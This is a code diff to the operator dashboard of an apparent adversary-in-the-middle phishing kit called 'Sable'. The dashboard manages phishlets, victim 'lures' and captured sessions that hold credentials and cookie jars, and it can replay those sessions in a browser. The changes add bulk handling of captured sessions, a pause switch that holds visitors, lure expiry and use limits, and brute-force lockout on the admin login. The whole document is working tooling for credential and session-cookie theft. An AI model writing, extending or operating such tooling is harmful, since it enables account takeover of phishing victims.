@@ -330,6 +330,7 @@ function page() {
     livePort: st.livePort,
     adminUser: ADMIN_USER,
     adminSource: ADMIN_PASS_SRC,
+    paused: !!engine.pauseReport().paused,
     startedAt: STARTED_AT,
     domainExpiry: setup.domainExpiry || null,
     domainExpiryDays: daysUntil(setup.domainExpiry),
@@ -756,7 +757,7 @@ body{-webkit-tap-highlight-color:transparent}
   var S = {
     view: (location.hash || '#/overview').slice(2) || 'overview',
     sessions: [], lures: [], logs: [], certs: [], phishlets: { loaded: [] }, dc: null, status: null, claims: [],
-    domains: null, rmZone: '', burn: null,
+    domains: null, rmZone: '', burn: null, sel: new Set(),
     f: { q: '', phishlet: '', ready: true, creds: false, sort: 'last_seen' },
     paused: localStorage.getItem('sable_pause') === '1',
     autoplay: localStorage.getItem('autoplay') === '1',
@@ -791,6 +792,7 @@ body{-webkit-tap-highlight-color:transparent}
     }).join('');
     var eng = $('#pillEngine');
     if (!st.started) { eng.className = 'pill warn'; eng.innerHTML = 'engine down'; }
+    else if (BOOT.paused) { eng.className = 'pill warn'; eng.innerHTML = 'paused - visitors held'; }
     else { eng.className = 'pill ok'; eng.innerHTML = '<span class="live-dot"></span>listening :' + st.httpsPort; }
     $('#pillReady').className = 'pill' + (ready ? ' ok' : '');
     $('#pillReady').textContent = ready + ' ready';
@@ -842,6 +844,7 @@ body{-webkit-tap-highlight-color:transparent}
     restoreScroll(keep);
     $$('[data-count]').forEach(function (el) { animate(el, Number(el.getAttribute('data-count'))); });
     if (v === 'live') renderClaims();
+    if (v === 'sessions') paintBulk();
     if (v === 'domains' && S.domains === null) loadDomains().then(function () { if (S.view === 'domains') repaint(); });
     if (v === 'burn') refreshBurn().then(function () { if (S.view === 'burn') repaint(); });
     if (v === 'logs') refreshLogs().then(function () { if (S.view === 'logs') repaint(); });
@@ -882,6 +885,7 @@ body{-webkit-tap-highlight-color:transparent}
     return '' +
       '<div style="display:flex;gap:8px;align-items:center;margin-bottom:12px">' +
         ic('globe', 15) + '<b>' + escx(BOOT.baseDomain || '') + '</b><span class="dim tiny">base domain</span><span style="flex:1"></span>' +
+        '<button class="btn ' + (BOOT.paused ? 'danger' : 'ghost') + ' sm" data-pause-toggle>' + ic(BOOT.paused ? 'play' : 'pause', 14) + (BOOT.paused ? 'Resume' : 'Pause') + '</button>' +
         '<button class="btn ghost sm" data-doctor>' + ic('shield', 14) + 'Domain health</button>' +
         '<button class="btn ghost sm" data-go="domains">' + ic('globe', 14) + 'Domains</button>' +
       '</div>' +
@@ -919,9 +923,11 @@ body{-webkit-tap-highlight-color:transparent}
         '<label class="chk"><input type="checkbox" id="fCreds" ' + (S.f.creds ? 'checked' : '') + '> Creds</label>' +
         '<select id="fSort"><option value="last_seen"' + (S.f.sort === 'last_seen' ? ' selected' : '') + '>Newest</option><option value="creds_count"' + (S.f.sort === 'creds_count' ? ' selected' : '') + '>Most creds</option><option value="cookie_count"' + (S.f.sort === 'cookie_count' ? ' selected' : '') + '>Most cookies</option></select>' +
         '<button class="btn ghost sm" data-clear-all title="Delete every stored cookie jar">' + ic('cookie', 13) + 'Clear all cookies</button>' +
-      '</div><div class="pb scroll" data-keep="scroll"><table><thead><tr><th></th><th>id</th><th class="col-opt">phishlet</th><th>account</th><th class="col-opt">ip</th><th>cookies</th><th class="col-opt">status</th><th>seen</th><th></th></tr></thead><tbody>' +
+        '<span id="bulkBar"></span>' +
+      '</div><div class="pb scroll" data-keep="scroll"><table><thead><tr><th style="width:32px"><input type="checkbox" id="selAll" title="Select all shown"></th><th></th><th>id</th><th class="col-opt">phishlet</th><th>account</th><th class="col-opt">ip</th><th>cookies</th><th class="col-opt">status</th><th>seen</th><th></th></tr></thead><tbody>' +
         (rows.length ? rows.map(function (s) {
           return '<tr class="click ' + (s.ready ? 'ready' : s.hasCreds ? 'creds' : '') + '" data-sid="' + escx(s.id) + '">' +
+            '<td><input type="checkbox" data-sel="' + escx(s.id) + '"' + (S.sel.has(s.id) ? ' checked' : '') + '></td>' +
             '<td style="width:36px">' + avatar(s.user || s.host || s.ip || s.id, 'avatar-sm') + '</td>' +
             '<td class="mono">' + escx(s.short) + (s.ready ? ' <span class="badge ready">READY</span>' : '') + '</td>' +
             '<td class="col-opt">' + escx(s.phishlet) + '</td>' +
@@ -932,8 +938,21 @@ body{-webkit-tap-highlight-color:transparent}
             '<td class="dim mono tnum">' + relAgo(s.last_seen) + '</td>' +
             '<td><div class="actions"><button class="btn sm" data-live="' + escx(s.id) + '">' + ic('external', 13) + '<span class="lbl">Live</span></button><button class="btn ghost sm" data-sb="' + escx(s.id) + '" title="Open in an isolated browser (noVNC)">' + ic('window', 13) + '<span class="lbl">Browser</span></button><button class="btn ghost sm" data-del="' + escx(s.id) + '" title="Delete session">' + ic('trash', 13) + '</button></div></td>' +
           '</tr>';
-        }).join('') : '<tr><td colspan="9">' + emptyState('sessions', 'No matching sessions', 'Adjust the filters or search.') + '</td></tr>') +
+        }).join('') : '<tr><td colspan="10">' + emptyState('sessions', 'No matching sessions', 'Adjust the filters or search.') + '</td></tr>') +
       '</tbody></table></div></section>';
+  }
+
+  // Bulk selection: bar appears with a live count when rows are ticked.
+  function paintBulk() {
+    var bar = $('#bulkBar');
+    if (!bar) return;
+    var n = S.sel.size;
+    bar.innerHTML = n
+      ? '<span class="pill">' + n + ' selected</span>' +
+        '<button class="btn ghost sm" data-bulk-clear>' + ic('cookie', 13) + 'Clear cookies</button>' +
+        '<button class="btn danger sm" data-bulk-del>' + ic('trash', 13) + 'Delete</button>' +
+        '<button class="btn ghost sm" data-bulk-none>' + ic('x', 13) + '</button>'
+      : '';
   }
 
   function viewLures() {
@@ -1249,11 +1268,14 @@ body{-webkit-tap-highlight-color:transparent}
     modal('<h3>New lure</h3><div class="desc">A victim link for the selected phishlet.</div>' +
       '<div class="field" style="margin-bottom:12px"><label>phishlet</label><select id="mLph">' + opts + '</select></div>' +
       '<div class="field" style="margin-bottom:12px"><label>label</label><input id="mLlabel" value="admin"></div>' +
-      '<div class="field"><label>landing path</label><input id="mLpath" value="/"></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>landing path</label><input id="mLpath" value="/"></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>expires</label><select id="mLttl">' +
+        '<option value="0">never</option><option value="3600000">1 hour</option><option value="86400000">24 hours</option><option value="604800000">7 days</option></select></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>max sign-ins (0 = unlimited)</label><input id="mLmax" type="number" min="0" value="0"></div>' +
       '<div class="row"><button class="btn ghost" data-close>Cancel</button><button class="btn" id="mCreate">' + ic('plus', 14) + 'Create</button></div>');
     $('#mCreate').addEventListener('click', async function () {
       try {
-        var l = await api('/api/lure/new', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ phishlet: $('#mLph').value, label: $('#mLlabel').value, path: $('#mLpath').value }) });
+        var l = await api('/api/lure/new', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ phishlet: $('#mLph').value, label: $('#mLlabel').value, path: $('#mLpath').value, ttlMs: Number($('#mLttl').value) || 0, maxUses: Number($('#mLmax').value) || 0 }) });
         closeModal();
         // Show it immediately (optimistic), then reconcile with the server list.
         S.lures = [l].concat(S.lures.filter(function (x) { return x.token !== l.token; }));
@@ -1460,8 +1482,65 @@ body{-webkit-tap-highlight-color:transparent}
     }
     var rv = t.closest && t.closest('[data-reveal]'); if (rv) { var sp = rv.parentElement.querySelector('[data-secret]'); if (rv.dataset.shown === '1') { sp.textContent = '••••••••'; rv.dataset.shown = ''; rv.textContent = 'show'; } else { sp.textContent = rv.dataset.reveal; rv.dataset.shown = '1'; rv.textContent = 'hide'; } return; }
     var rev = t.closest && t.closest('[data-revoke]'); if (rev) { ev.preventDefault(); return confirmModal('Revoke lure?', 'New victims using it will get the decoy.', async function () { try { await api('/api/lure/revoke', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ token: rev.dataset.revoke }) }); toast('Lure revoked', 'ok'); await refreshLures(); render(); } catch (e) { toast('Revoke failed', 'bad'); } }); }
-    var ca = t.closest && t.closest('[data-clear-cookies]'); if (ca) {
-      ev.preventDefault(); var cid = ca.dataset.clearCookies;
+    // bulk selection: tick boxes do not open the drawer
+    var cb = t.closest && t.closest('input[data-sel]');
+    if (cb) {
+      ev.stopPropagation();
+      if (cb.checked) S.sel.add(cb.dataset.sel); else S.sel.delete(cb.dataset.sel);
+      paintBulk();
+      return;
+    }
+    if (t.id === 'selAll') {
+      var ids = filtered().map(function (s) { return s.id; });
+      if (t.checked) ids.forEach(function (i) { S.sel.add(i); }); else S.sel.clear();
+      $$('[data-sel]').forEach(function (i) { i.checked = t.checked; });
+      paintBulk();
+      return;
+    }
+    var bnone = t.closest && t.closest('[data-bulk-none]');
+    if (bnone) { ev.preventDefault(); S.sel.clear(); $$('[data-sel]').forEach(function (i) { i.checked = false; }); var sa = $('#selAll'); if (sa) sa.checked = false; paintBulk(); return; }
+    var bclear = t.closest && t.closest('[data-bulk-clear]');
+    if (bclear) {
+      ev.preventDefault();
+      var cids = Array.from(S.sel);
+      return confirmModal('Clear cookies on ' + cids.length + ' session(s)?', 'Their jars are deleted. Sessions and credentials stay.', async function () {
+        var n = 0;
+        for (var i = 0; i < cids.length; i++) {
+          try { await api('/api/session/' + encodeURIComponent(cids[i]) + '/clear-cookies', { method: 'POST' }); n++; } catch (e) { /* next */ }
+        }
+        toast('Cookies cleared', 'ok', n + ' session(s)');
+        S.sel.clear(); await refreshSessions(); lastSig = ''; render(true);
+      });
+    }
+    var bdel = t.closest && t.closest('[data-bulk-del]');
+    if (bdel) {
+      ev.preventDefault();
+      var dids = Array.from(S.sel);
+      return confirmModal('Delete ' + dids.length + ' session(s)?', 'Sessions, credentials and jars are removed.', async function () {
+        var n = 0;
+        for (var i = 0; i < dids.length; i++) {
+          try { await api('/api/session/' + encodeURIComponent(dids[i]) + '/delete', { method: 'POST' }); n++; } catch (e) { /* next */ }
+        }
+        toast('Sessions deleted', 'ok', n + ' session(s)');
+        S.sel.clear(); await refreshSessions(); lastSig = ''; render(true);
+      });
+    }
+    var pt = t.closest && t.closest('[data-pause-toggle]'); if (pt) {
+      ev.preventDefault();
+      var goPause = !BOOT.paused;
+      return confirmModal(goPause ? 'Pause the apex?' : 'Resume the apex?',
+        goPause
+          ? 'New visitors get a "back shortly" page. Replays and logins already in progress keep working. Nothing is captured while paused.'
+          : 'New visitors reach the real sign-in page again.',
+        async function () {
+          try {
+            await api(goPause ? '/api/pause' : '/api/resume', { method: 'POST', headers: { 'content-type': 'application/json' }, body: '{}' });
+            BOOT.paused = goPause; lastSig = ''; render(true);
+            toast(goPause ? 'Paused' : 'Resumed', 'ok');
+          } catch (e) { toast(goPause ? 'Pause failed' : 'Resume failed', 'bad', e.message); }
+        });
+    }
+    var ca = t.closest && t.closest('[data-clear-cookies]'); if (ca) {      ev.preventDefault(); var cid = ca.dataset.clearCookies;
       return confirmModal('Clear all cookies?', 'Deletes every stored cookie snapshot for this session. Credentials and the session row stay; replays stop working until it is recaptured.', async function () {
         try {
           var r = await api('/api/session/' + encodeURIComponent(cid) + '/clear-cookies', { method: 'POST' });
@@ -1558,6 +1637,17 @@ body{-webkit-tap-highlight-color:transparent}
 
 // ---------------------------------------------------------------- admin server
 
+// Basic auth has no lockout of its own and the dashboard is public, so a
+// password can be guessed forever. 5 misses from one IP parks it for 15 min.
+const LOGIN_MAX_FAILS = Number(process.env.SABLE_LOGIN_MAX || process.env.AITM_LOGIN_MAX) || 5;
+const LOGIN_BLOCK_MS = Number(process.env.SABLE_LOGIN_BLOCK_MS || process.env.AITM_LOGIN_BLOCK_MS) || 15 * 60 * 1000;
+const loginFails = new Map(); // ip -> { fails, blockedUntil }
+function loginIp(req) {
+  const cf = req.headers['cf-connecting-ip'];
+  if (typeof cf === 'string' && cf.trim()) return cf.split(',')[0].trim();
+  return (req.socket && req.socket.remoteAddress) || 'unknown';
+}
+
 const admin = http.createServer(async (req, res) => {
   const u = new URL(req.url, `http://${req.headers.host || 'localhost'}`);
   const send = (code, type, body) => { res.writeHead(code, { 'content-type': type, 'cache-control': 'no-store' }); res.end(body); };
@@ -1569,11 +1659,35 @@ const admin = http.createServer(async (req, res) => {
   });
 
   if (ADMIN_PASS && u.pathname !== '/healthz') {
+    const ip = loginIp(req);
+    const state = loginFails.get(ip);
+    if (state && state.blockedUntil > Date.now()) {
+      const secs = Math.ceil((state.blockedUntil - Date.now()) / 1000);
+      res.writeHead(429, {
+        'retry-after': String(secs),
+        'content-type': 'text/plain',
+        'cache-control': 'no-store'
+      });
+      return res.end(`too many attempts, retry in ${secs}s`);
+    }
     const hdr = req.headers.authorization || '';
     const expect = 'Basic ' + Buffer.from(`${ADMIN_USER}:${ADMIN_PASS}`).toString('base64');
     if (hdr !== expect) {
+      const s = state || { fails: 0, blockedUntil: 0 };
+      s.fails++;
+      if (s.fails >= LOGIN_MAX_FAILS) {
+        s.fails = 0;
+        s.blockedUntil = Date.now() + LOGIN_BLOCK_MS;
+        console.log(`${ts()} [admin] auth lockout for ${ip} (${Math.round(LOGIN_BLOCK_MS / 1000)}s)`);
+      }
+      loginFails.set(ip, s);
       res.writeHead(401, { 'www-authenticate': 'Basic realm="Sable", charset="UTF-8"', 'content-type': 'text/plain' });
       return res.end('auth required');
+    }
+    if (state) loginFails.delete(ip);
+    if (loginFails.size > 5000) {
+      const now = Date.now();
+      for (const [k, v] of loginFails) if (v.blockedUntil < now) loginFails.delete(k);
     }
   }
 
@@ -1675,6 +1789,18 @@ const admin = http.createServer(async (req, res) => {
     const creds = credsForMany(list.map((s) => s.id));
     return json(list.map((s) => sessionView(s, creds.get(s.id))));
   }
+  if (u.pathname === '/api/pause.json') return json(engine.pauseReport());
+  if (u.pathname === '/api/pause') {
+    const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
+    const r = engine.pause(b.note || '');
+    console.log(`${ts()} [admin] PAUSED (visitors held)`);
+    return json(r);
+  }
+  if (u.pathname === '/api/resume') {
+    engine.resume();
+    console.log(`${ts()} [admin] RESUMED`);
+    return json({ paused: false });
+  }
   if (u.pathname === '/api/cookies/clear-all') {
     try {
       const r = engine.clearAllCookies();
@@ -1752,7 +1878,13 @@ const admin = http.createServer(async (req, res) => {
     try {
       const names = engine.listPhishlets().loaded.map((p) => p.name);
       const phishlet = b.phishlet || (names.includes('microsoft') ? 'microsoft' : names[0]);
-      const lure = engine.createLure({ phishlet, path: b.path || '/', label: b.label || 'admin' });
+      const lure = engine.createLure({
+        phishlet,
+        path: b.path || '/',
+        label: b.label || 'admin',
+        maxUses: Number(b.maxUses) > 0 ? Number(b.maxUses) : 0,
+        ttlMs: Number(b.ttlMs) > 0 ? Number(b.ttlMs) : 0
+      });
       console.log(`${ts()} [admin] lure created for ${phishlet}: ${lure.url}`);
       return json(lure);
     } catch (err) { return json({ error: err.message }, 400); }
